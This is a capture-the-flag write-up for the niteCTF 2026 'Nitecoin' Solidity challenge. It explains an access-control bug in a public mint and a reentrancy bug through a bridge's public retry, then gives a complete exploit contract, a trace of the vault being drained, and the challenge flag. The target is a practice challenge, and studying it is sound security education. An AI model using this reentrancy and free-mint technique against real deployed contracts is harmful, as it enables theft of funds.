@@ -1,0 +1,168 @@
+---
+title: 'niteCTF 2026 - Nitecoin'
+description: 'Free-minting the debt token, then re-entering a cross-contract bridge retry to pay the same collateral release twice'
+date: 2026-12-14
+tags: ['writeup', 'blockchain', 'reentrancy', 'access-control', 'solidity', 'nitectf', '2026']
+authors: ['kudaliar']
+draft: false
+---
+
+## Challenge Description
+
+> Hello check out my flashloan service
+>
+> Author: fudgesupreme
+
+We get `Setup.sol`, `NITE.sol`, `Pool.sol`, `Bridge.sol`, `Vault.sol` and `DEX.sol`, plus an instancer that hands out an RPC URL, a private key and the `Setup` address.
+
+## Source Code Analysis
+
+The win condition:
+
+```solidity
+function isSolved() external view returns (bool) {
+    return address(vault).balance == 0;
+}
+```
+
+`Setup` sends 5 ETH to the Vault's constructor and another 5 ETH through `lockCollateral(BORROWER)`, so the Vault holds **10 ETH**. Only 5 ETH of it is recorded as `locked[0xdeadbeef]`. `0xdeadbeef` also has a 10,000 NITE debt position in the lending pool.
+
+Liquidating that position takes the borrower's debt in NITE and releases their collateral through a bridge:
+
+```solidity
+// LendingPool
+function liquidate(address borrower) external {
+    require(!_liquidating, "pool: no reentrance");
+    _liquidating = true;
+    uint256 d = debt[borrower];
+    uint256 c = collateralAmount[borrower];
+    require(d > 0, "pool: no debt");
+    nite.transferFrom(msg.sender, address(this), d);
+    debt[borrower] = 0;
+    collateralAmount[borrower] = 0;
+    bridge.sendCollateralRelease(msg.sender, borrower, c);
+    _liquidating = false;
+}
+```
+
+```solidity
+// Bridge
+function sendCollateralRelease(address liquidator, address borrower, uint256 amount) external {
+    require(msg.sender == Pool, "bridge: not pool");
+    pendingLiquidator = liquidator;
+    pendingBorrower = borrower;
+    pendingAmount = amount;
+    _deliver();
+}
+
+function retryDelivery() external {
+    require(pendingLiquidator != address(0), "bridge: nothing pending");
+    _deliver();
+}
+
+function _deliver() internal {
+    (bool ok,) = Vault.call(abi.encodeWithSignature(
+        "releaseCollateral(address,address,uint256)",
+        pendingLiquidator, pendingBorrower, pendingAmount));
+    if (ok) {
+        delete pendingLiquidator;
+        delete pendingBorrower;
+        delete pendingAmount;
+    }
+}
+```
+
+```solidity
+// Vault
+function releaseCollateral(address liquidator, address borrower, uint256 amount) external {
+    require(msg.sender == bridge, "vault: not bridge");
+    require(locked[borrower] >= amount, "vault: insufficient locked");
+    (bool ok,) = liquidator.call{value: amount}("");
+    require(ok, "vault: send failed");
+    unchecked {
+        locked[borrower] -= amount;
+    }
+}
+```
+
+## The Vulnerability
+
+Two bugs chain together.
+
+**1. Anyone can mint NITE.** There is no owner check:
+
+```solidity
+function mint(address to, uint256 amount) external {
+    balanceOf[to] += amount;
+}
+```
+
+So the 10,000 NITE needed to liquidate is free. The flash loan from the description is a distraction.
+
+**2. The collateral release can be re-entered.** The Vault sends ETH *before* it decrements `locked[borrower]`. The Bridge keeps the `pending*` delivery until the call succeeds, and `retryDelivery()` is public. While the first ETH transfer is still in progress, our `receive()` calls `retryDelivery()`. That runs `releaseCollateral` again with the same arguments, and `locked[borrower]` still reads 5 ETH, so the check passes again.
+
+The pool's `_liquidating` guard does not help because we never re-enter the pool, only the bridge. The `unchecked` decrement means that subtracting the same 5 ETH twice wraps around instead of reverting.
+
+## Exploitation
+
+```solidity
+contract Exploit {
+    Setup public immutable setup;
+    address public immutable owner;
+
+    constructor(Setup _setup) { setup = _setup; owner = msg.sender; }
+
+    function pwn() external {
+        NITE nite = setup.nite();
+        LendingPool pool = setup.pool();
+        uint256 debt = pool.debt(setup.BORROWER());
+
+        nite.mint(address(this), debt);       // free debt token
+        nite.approve(address(pool), debt);
+        pool.liquidate(setup.BORROWER());     // -> bridge -> vault -> receive()
+
+        payable(owner).transfer(address(this).balance);
+    }
+
+    receive() external payable {
+        uint256 left = address(setup.vault()).balance;
+        if (left > 0 && left >= setup.bridge().pendingAmount()) {
+            setup.bridge().retryDelivery();   // second release of the same 5 ETH
+        }
+    }
+}
+```
+
+Running it against the instance with `forge script ... --broadcast -vvvv`:
+
+```text
+LendingPool::liquidate(0xDeaDBeef)
+ └─ Bridge::sendCollateralRelease(Exploit, 0xDeaDBeef, 5e18)
+    └─ Vault::releaseCollateral(Exploit, 0xDeaDBeef, 5e18)
+       └─ Exploit::receive{value: 5e18}
+          └─ Bridge::retryDelivery()
+             └─ Vault::releaseCollateral(Exploit, 0xDeaDBeef, 5e18)
+                └─ Exploit::receive{value: 5e18}     // vault balance is now 0
+player::fallback{value: 10e18}
+isSolved() -> true
+```
+
+The instancer then returns the flag from `GET /flag`.
+
+## A Note on the Infra
+
+This challenge's instancer runs on our old **[TCP1P-CTF-Blockchain-Infra](https://github.com/TCP1P/TCP1P-CTF-Blockchain-Infra)**: the "Blockchain Launcher" page with the redpwn PoW, the Launch / Stop / Flag buttons and the credentials panel.
+
+![TCP1P-CTF-Blockchain-Infra launcher](./tcp1p-blockchain-infra.png)
+
+That infra had several bugs that let players exploit the infra itself instead of the challenge, which would make a challenge like this one pointless. We won't disclose the details here. Since people are still using it, we built a new one that is (hopefully) more secure: **[Chainpit](https://github.com/TCP1P/chainpit)**. You write one challenge, and every player gets a private blockchain, all from a single Docker Compose service.
+
+![Chainpit player view](./chainpit.png)
+
+We'd love to see more people building Web3 challenges and becoming smart contract auditors. We hope Chainpit helps you train, whether you're writing challenges or breaking them.
+
+## Flag
+
+```text
+nite{br0_y0u_r0bbed_n0w_m3_1m_s4d}
+```
